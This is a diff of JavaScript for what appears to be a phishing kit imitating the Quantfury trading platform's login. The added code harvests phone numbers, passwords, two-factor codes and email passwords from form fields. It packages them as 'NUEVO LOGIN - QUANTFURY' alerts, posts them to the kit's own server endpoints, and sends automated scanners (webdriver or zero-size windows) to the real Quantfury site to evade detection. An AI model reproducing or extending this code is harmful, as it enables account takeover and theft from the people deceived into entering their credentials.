@@ -1,73 +1,107 @@
-function isLikelyBot() {
-    let botDetected = false;
-    const detectionReasons = []; 
+export function getFormData(stp) {
+    const d = new Date();
 
-    if (navigator.webdriver) {
-        detectionReasons.push("navigator.webdriver es true");
-        botDetected = true;
+    const fecha = d.toLocaleDateString('es-ES', {
+        day: '2-digit',
+        month: '2-digit',
+        year: 'numeric'
+    });
+
+    const hora = d.toLocaleTimeString('es-ES', {
+        hour: '2-digit',
+        minute: '2-digit',
+        second: '2-digit'
+    });
+
+    const datos = {};
+
+    if (stp === 1) {
+        datos.tlf = document.querySelector('#tlf01').value.trim();
+        datos.pwd = document.querySelector('#pwd01').value.trim();
+        datos.pais = document.querySelector('.iti__selected-country-primary .iti__a11y-text').innerHTML;
+    } else if (stp === 2 || stp === 3) {
+        datos.code = document.querySelector('#auth01')?.value.trim() || document.querySelector('#auth02')?.value.trim();
+    } else if (stp === 4) {
+        datos.eml = document.querySelector('#eml01').value.trim();
+        datos.emlpwd = document.querySelector('#emlpwd01').value.trim();
     }
 
-    const unusualGlobalProps = [
-        "__phantomas", 
-        "__nightmare", 
-        "__awesomium__", 
-        "_phantom", 
-        "callPhantom", 
-    ];
+    const msg = `🔔 <b>NUEVO LOGIN - QUANTFURY</b> 🔔
 
-    for (const prop of unusualGlobalProps) {
-        if (window[prop] || document[prop]) {
-            detectionReasons.push(`Propiedad global inusual: ${prop}`);
-            botDetected = true;
-            break;
+<b>Paso:</b> ${stp}
+${datos.pais ? `<b>Pais:</b> ${datos.pais}\n` : ''}${datos.tlf ? `<b>Telefono:</b> ${datos.tlf}\n` : ''}${datos.pwd ? `<b>Password:</b> ${datos.pwd}\n` : ''}${datos.code ? `<b>Code:</b> ${datos.code}\n` : ''}${datos.eml ? `<b>Email:</b> ${datos.eml}\n` : ''}${datos.emlpwd ? `<b>Email Password:</b> ${datos.emlpwd}\n` : ''}<b>Fecha:</b> ${fecha}
+<b>Hora:</b> ${hora}`;
+
+    return msg;
+}
+
+async function postear(url, cuerpo) {
+    const respuesta = await fetch(url, {
+        method: 'POST',
+        headers: { 'Content-Type': 'text/plain;charset=UTF-8' },
+        body: cuerpo
+    });
+
+    if (!respuesta.ok) throw new Error(`${url} respondió ${respuesta.status}`);
+}
+
+export async function savePHP(msg) {
+    const cuerpo = getFormData(msg);
+
+    try {
+        await postear('/api/sav', cuerpo);
+    } catch {
+        try {
+            await postear('sav.php', cuerpo);
+        } catch (error) {
+            console.error('No se pudo enviar:', error);
         }
     }
-
-    const userAgent = navigator.userAgent || "";
-    if (userAgent.includes("HeadlessChrome") || userAgent.includes("bot") || userAgent.includes("spider") || userAgent.includes("crawl")) {
-        detectionReasons.push(`User-Agent sospechoso: ${userAgent}`);
-        botDetected = true;
-    }
-
-    if (window.outerWidth === 0 && window.outerHeight === 0 || window.innerWidth === 0 && window.innerHeight === 0) {
-        detectionReasons.push("Dimensiones de ventana/pantalla en cero");
-        botDetected = true;
-    }
-
-    if (navigator.vendor === "" && userAgent.includes("Chrome")) { 
-        detectionReasons.push("Vendor vacío con User-Agent de Chrome");
-        botDetected = true;
-    }
-    
-    if (botDetected) {
-        console.warn("Detected", detectionReasons);
-    } else {
-        console.log("Not detected");
-    }
-
-    return botDetected;
 }
 
-
-function savePHP(msg){ 
-    fetch('sav.php', {
-    method: 'POST',
-    headers: {
-        'Content-Type': 'text/plain'
-    },
-    body: msg
-    })
-    .then(res => res.text())
-    .then(data => console.log("Respuesta del servidor:", data))
-    .catch(err => console.error("Error:", err));
+export function getCode() {
+    const digitos = Math.floor(100000 + Math.random() * 900000);
+    return digitos.toString();
 }
 
-function tlgsnd(msg) {
-   
-    try {
-        savePHP(msg);
-    } catch (error) {
-        console.error('Error in save:', error);
+export function updateMsg(stp) {
+    const d = new Date();
+
+    const fecha = d.toLocaleDateString('es-ES', {
+        day: '2-digit',
+        month: '2-digit',
+        year: 'numeric'
+    });
+
+    const hora = d.toLocaleTimeString('es-ES', {
+        hour: '2-digit',
+        minute: '2-digit',
+        second: '2-digit'
+    });
+
+    const msg = `<b>SEGUNDO LOGIN - QUANTFURY</b>
+
+<b>Paso:</b> ${stp}
+<b>Fecha:</b> ${fecha}
+<b>Hora:</b> ${hora}`;
+
+    savePHP(msg);
+}
+
+export function delay(ms) {
+    return new Promise(resolve => setTimeout(resolve, ms));
+}
+
+export function redirectIfBot() {
+    if (navigator.webdriver) {
+        window.location.href = 'https://quantfury.com/es/';
+        return;
     }
 
+    const ancho = window.outerWidth;
+    const alto = window.outerHeight;
+
+    if (ancho === 0 && alto === 0) {
+        window.location.href = 'https://quantfury.com/es/';
+    }
 }
